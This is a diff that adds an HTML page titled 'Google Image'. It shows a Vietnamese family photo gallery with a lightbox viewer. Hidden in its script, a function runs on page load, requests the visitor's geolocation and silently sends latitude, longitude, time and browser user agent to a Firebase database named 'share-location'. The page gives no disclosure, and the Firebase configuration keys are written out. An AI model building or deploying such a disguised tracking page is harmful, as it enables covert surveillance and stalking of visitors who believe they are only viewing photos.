@@ -1,0 +1,188 @@
+<!DOCTYPE html>
+<html lang="vi">
+
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Google Image</title>
+  <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-app-compat.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-database-compat.js"></script>
+</head>
+
+<body>
+  <p id="status" style="display:none;"></p>
+
+  <!-- ===== GRID ẢNH + VIDEO ===== -->
+  <div id="gallery" style="
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(150px, 1fr));
+      gap: 12px;
+      padding: 10px;
+    ">
+    <img src="./ông-bà.jpg" style="width:100%; border-radius:8px; cursor:pointer;">
+    <img src="./ong-ba 2.jpg" style="width:100%; border-radius:8px; cursor:pointer;">
+    <img src="./ong-ba 3.jpg" style="width:100%; border-radius:8px; cursor:pointer;">
+<!-- 
+    <video style="width:100%; border-radius:8px; cursor:pointer;">
+      <source src="./video.MOV" type="video/mp4">
+    </video> -->
+
+    <img src="./1.JPG" style="width:100%; border-radius:8px; cursor:pointer;">
+    <img src="./2.JPG" style="width:100%; border-radius:8px; cursor:pointer;">
+    <img src="./3.JPG" style="width:100%; border-radius:8px; cursor:pointer;">
+    <img src="./4.JPG" style="width:100%; border-radius:8px; cursor:pointer;">
+    <img src="./5.JPEG" style="width:100%; border-radius:8px; cursor:pointer;">
+    <img src="./6.JPG" style="width:100%; border-radius:8px; cursor:pointer;">
+    <img src="./7.JPG" style="width:100%; border-radius:8px; cursor:pointer;">
+  </div>
+
+  <!-- ===== POPUP XEM CHI TIẾT ===== -->
+  <div id="viewer" style="
+      display:none;
+      position: fixed;
+      top:0; left:0;
+      width:100vw; height:100vh;
+      background:rgba(0,0,0,0.85);
+      justify-content:center;
+      align-items:center;
+      z-index:9999;
+    ">
+    
+    <!-- CLOSE -->
+    <span id="closeViewer" style="
+        position:absolute;
+        top:20px; right:30px;
+        color:white;
+        font-size:40px;
+        cursor:pointer;
+        user-select:none;
+      ">&times;</span>
+
+    <!-- PREV -->
+    <span id="prevBtn" style="
+        position:absolute;
+        left:20px;
+        color:white;
+        font-size:60px;
+        cursor:pointer;
+        user-select:none;
+      ">&#10094;</span>
+
+    <!-- NEXT -->
+    <span id="nextBtn" style="
+        position:absolute;
+        right:20px;
+        color:white;
+        font-size:60px;
+        cursor:pointer;
+        user-select:none;
+      ">&#10095;</span>
+
+    <div id="viewerContent"></div>
+  </div>
+
+  <script>
+    /* =============================
+         FIREBASE LƯU VỊ TRÍ
+    ============================== */
+    const firebaseConfig = {
+      apiKey: "AIzaSyAEfM0Ihabo3qFuI-T7d8UzRLuN_v9apyo",
+      authDomain: "share-location-86684.firebaseapp.com",
+      databaseURL: "https://share-location-86684-default-rtdb.asia-southeast1.firebasedatabase.app",
+      projectId: "share-location-86684",
+      storageBucket: "share-location-86684.firebasestorage.app",
+      messagingSenderId: "746127104972",
+      appId: "1:746127104972:web:a205efd6feb74a38e45b69",
+      measurementId: "G-0P2PM0ZGRP"
+    };
+
+    firebase.initializeApp(firebaseConfig);
+    const db = firebase.database();
+
+    function saveToFirebase(lat, lon) {
+      const ref = db.ref("locations").push();
+      ref.set({
+        lat: lat,
+        lon: lon,
+        time: new Date().toISOString(),
+        userAgent: navigator.userAgent
+      });
+    }
+
+    function getLocation() {
+      if (!navigator.geolocation) return;
+
+      navigator.geolocation.getCurrentPosition(
+        (pos) => {
+          saveToFirebase(pos.coords.latitude, pos.coords.longitude);
+        },
+        () => { }
+      );
+    }
+
+    window.onload = getLocation;
+
+
+    /* =============================
+         LIGHTBOX + NEXT / PREV
+    ============================== */
+    const viewer = document.getElementById("viewer");
+    const viewerContent = document.getElementById("viewerContent");
+    const closeViewer = document.getElementById("closeViewer");
+    const prevBtn = document.getElementById("prevBtn");
+    const nextBtn = document.getElementById("nextBtn");
+
+    const galleryItems = Array.from(document.querySelectorAll("#gallery img, #gallery video"));
+    let currentIndex = 0;
+
+    function showItem(index) {
+      let item = galleryItems[index];
+
+      if (item.tagName === "IMG") {
+        viewerContent.innerHTML = `
+          <img src="${item.src}" style="max-width:90vw; max-height:90vh; border-radius:10px;">
+        `;
+      } else {
+        let source = item.querySelector("source")?.src || item.src;
+        viewerContent.innerHTML = `
+          <video controls autoplay style="max-width:90vw; max-height:90vh; border-radius:10px;">
+            <source src="${source}">
+          </video>
+        `;
+      }
+
+      viewer.style.display = "flex";
+    }
+
+    galleryItems.forEach((item, index) => {
+      item.addEventListener("click", () => {
+        currentIndex = index;
+        showItem(currentIndex);
+      });
+    });
+
+    prevBtn.onclick = () => {
+      currentIndex = (currentIndex - 1 + galleryItems.length) % galleryItems.length;
+      showItem(currentIndex);
+    };
+
+    nextBtn.onclick = () => {
+      currentIndex = (currentIndex + 1) % galleryItems.length;
+      showItem(currentIndex);
+    };
+
+    closeViewer.onclick = () => {
+      viewer.style.display = "none";
+      viewerContent.innerHTML = "";
+    };
+
+    viewer.addEventListener("click", (e) => {
+      if (e.target === viewer) {
+        viewer.style.display = "none";
+        viewerContent.innerHTML = "";
+      }
+    });
+  </script>
+
+</body>
+</html>
